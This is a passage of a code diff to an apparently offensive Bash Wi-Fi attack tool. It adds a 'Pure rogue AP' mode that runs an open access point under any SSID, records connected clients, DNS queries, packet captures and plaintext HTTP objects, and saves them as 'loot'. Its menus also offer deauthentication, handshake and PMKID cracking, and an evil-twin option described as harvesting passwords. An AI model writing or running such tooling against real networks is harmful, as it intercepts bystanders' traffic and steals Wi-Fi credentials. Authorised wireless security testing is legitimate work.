+      "$BOLD" "$ssid" "$RESET" "$ch" "$ROGUE_IFACE" "$GREY" "$RESET"
+    printf '      Uptime   : %s%ss%s   clients seen: %s%s%s   DNS queries: %s%s%s\n' \
+      "$BOLD" "$up" "$RESET" "$GREEN$BOLD" "${cl:-0}" "$RESET" "$BOLD" "$dns_now" "$RESET"
+    printf '      Pcap     : %s%s%s   %s(staged loot finalizes on Ctrl+C)%s\n' \
+      "$BOLD" "$([[ -n "$ROGUE_CAP_PID" ]] && printf 'recording' || printf 'off')" "$RESET" "$GREY" "$RESET"
+    (( pcap_sz > 0 )) && printf '      Pcap size: %s%s bytes%s\n' "$BOLD" "$pcap_sz" "$RESET"
+    echo
+    say "  ${GREY}Recent AP events:${RESET}"
+    printf '%s' "$DIM"; tail -n 5 "$airlog" 2>/dev/null | sed 's/^/      /'; printf '%s' "$RESET"
+    echo
+    say "  ${GREY}Recent DNS queries:${RESET}"
+    printf '%s' "$DIM"; grep 'query\[' "$dnslog" 2>/dev/null | tail -n 5 | sed 's/^/      /'; printf '%s' "$RESET"
+    echo
+    printf '  %sCtrl+C%s to stop the AP and save structured loot.\n' "$YELLOW$BOLD" "$RESET"
+
+    if (( ${cl:-0} > 0 && got_clients == 0 )); then
+      got_clients=1; bell
+      echo; printf '%s' "$GREEN$BOLD"
+      cat <<'BOX'
+  ╔══════════════════════════════════════════════╗
+  ║   ✓  CLIENT CONNECTED TO THE ROGUE AP.       ║
+  ╚══════════════════════════════════════════════╝
+BOX
+      printf '%s' "$RESET"
+    fi
+    sleep 2
+  done
+  trap '' INT TERM
+
+  local end iface_label; end=$(date +%s); iface_label="$ROGUE_IFACE"
+  rogue_teardown
+  info "Folding the AP and writing structured loot..."
+  local dest=""
+  dest="$(rogue_finalize "$ROGUE_STAGE" "$ssid" "$ch" "$iface_label" "$start" "$end" || true)"
+  # ROGUE_IFACE was cleared by teardown; preserve original iface label for README
+  if [[ -z "$dest" ]]; then
+    warn "Couldn't write loot folder under ${TDMON_LOOT_BASE:-/root/tdmon-loot}."
+  else
+    echo
+    local ncl ndom
+    ncl="$(awk 'NR>1{n++} END{print n+0}' "$dest/clients.tsv" 2>/dev/null || echo 0)"
+    ndom="$(awk 'NR>1{n++} END{print n+0}' "$dest/domains-visited.tsv" 2>/dev/null || echo 0)"
+    ok "ROGUE AP SESSION SAVED"
+    printf '      Loot folder : %s%s%s\n' "$BOLD" "$dest" "$RESET"
+    printf '      Clients     : %s   Domains: %s\n' "${ncl:-0}" "${ndom:-0}"
+    printf '      Files       : README.txt clients.tsv domains-visited.tsv events.log\n'
+    if [[ -f "$dest/capture.pcap" ]]; then
+      printf '                    capture.pcap (%s bytes)\n' "$(stat -c%s "$dest/capture.pcap" 2>/dev/null || echo '?')"
+    fi
+    [[ -d "$dest/http-objects" ]] && printf '                    http-objects/ (plaintext HTTP only)\n'
+    printf '      Raw logs    : logs/airbase.log logs/dnsmasq.log\n'
+    bell
+  fi
+  trap 'exit 130' INT TERM
+  echo
+  printf '  %sPress ENTER to continue...%s ' "$DIM" "$RESET"
+  read -r _ || true
+}
+
+# ----------------------------------------------------------------------------
 # Find the bundled South-Indian wordlist (installed or in-repo).
 # ----------------------------------------------------------------------------
 # Resolve a bundled wordlist by filename (installed path or in-repo).
@@ -2061,12 +2699,13 @@ scan_and_attack() {
       printf '    %s2%s) The full heist          %s(capture handshake, then crack)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
       printf '    %s3%s) The quiet pickpocket    %s(clientless PMKID — no deauth, no client)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
       printf '    %s4%s) The evil twin           %s(clone the SSID on one card, harvest the password)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
+      printf '    %s5%s) Pure rogue AP          %s(open AP with any SSID, collect client data)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
       printf '    %sb%s) Back to the target list\n\n' "$BOLD" "$RESET"
       MODE=""
       while true; do
-        printf '  %sPick 1, 2, 3, 4 or b:%s ' "$BOLD" "$RESET"; read -r MODE || return
-        [[ "$MODE" =~ ^[1234bB]$ ]] && break
-        warn "1, 2, 3, 4, or b to go back."
+        printf '  %sPick 1, 2, 3, 4, 5 or b:%s ' "$BOLD" "$RESET"; read -r MODE || return
+        [[ "$MODE" =~ ^[12345bB]$ ]] && break
+        warn "1, 2, 3, 4, 5, or b to go back."
       done
       [[ "$MODE" == b || "$MODE" == B ]] && continue   # back to target list
 
@@ -2075,6 +2714,7 @@ scan_and_attack() {
         2) do_capture_crack ;;
         3) do_pmkid ;;
         4) do_evil_twin ;;
+        5) do_rogue_ap "$T_ESSID" "$T_CH" ;;
       esac
 
       post_menu; pm=$?
@@ -2138,9 +2778,10 @@ do_offline_crack() {
   explain "You can crack any capture you already have: a .cap/.pcapng handshake, or a .hc22000 hashcat file."
   echo
   local -a files=(); local f
+  local out_base="${TDMON_OUT_BASE:-/root}" loot_base="${TDMON_LOOT_BASE:-/root/tdmon-loot}"
   while IFS= read -r f; do [[ -n "$f" ]] && files+=("$f"); done < <(
-    ls -1t /root/*.cap /root/*.pcapng /root/*.hc22000 \
-          /root/tdmon-loot/*/*.cap /root/tdmon-loot/*/*.pcapng /root/tdmon-loot/*/*.hc22000 2>/dev/null)
+    ls -1t "$out_base"/*.cap "$out_base"/*.pcapng "$out_base"/*.hc22000 \
+          "$loot_base"/*/*.cap "$loot_base"/*/*.pcapng "$loot_base"/*/*.hc22000 2>/dev/null)
   if (( ${#files[@]} )); then
     say "  ${BOLD}Captures found:${RESET}"
     local i
@@ -2271,16 +2912,18 @@ main() {
     say "  ${BOLD}Home — what are we doing?${RESET}"; echo
     printf '    %s1%s) Scan & attack             %s(find a target → deauth / capture / PMKID / evil twin)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
     printf '    %s2%s) Crack an existing capture %s(offline — .cap / .pcapng / .hc22000)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
-    printf '    %s3%s) Settings\n' "$BOLD" "$RESET"
+    printf '    %s3%s) Rogue AP                  %s(open AP with any SSID, collect client data)%s\n' "$BOLD" "$RESET" "$GREY" "$RESET"
+    printf '    %s4%s) Settings\n' "$BOLD" "$RESET"
     printf '    %sh%s) Help      %sq%s) Quit\n\n' "$BOLD" "$RESET" "$BOLD" "$RESET"
     printf '  %sChoose:%s ' "$BOLD" "$RESET"; read -r HC || exit 0
     case "$HC" in
       1|"") scan_and_attack ;;
       2) do_offline_crack ;;
-      3) settings_menu ;;
+      3) do_rogue_ap ;;
+      4) settings_menu ;;
       h|H) show_help; echo; printf '  %sPress ENTER to return Home...%s ' "$DIM" "$RESET"; read -r _ || exit 0 ;;
       q|Q) exit 0 ;;
-      *) warn "1, 2, 3, h or q."; sleep 1 ;;
+      *) warn "1, 2, 3, 4, h or q."; sleep 1 ;;
     esac
   done
 }
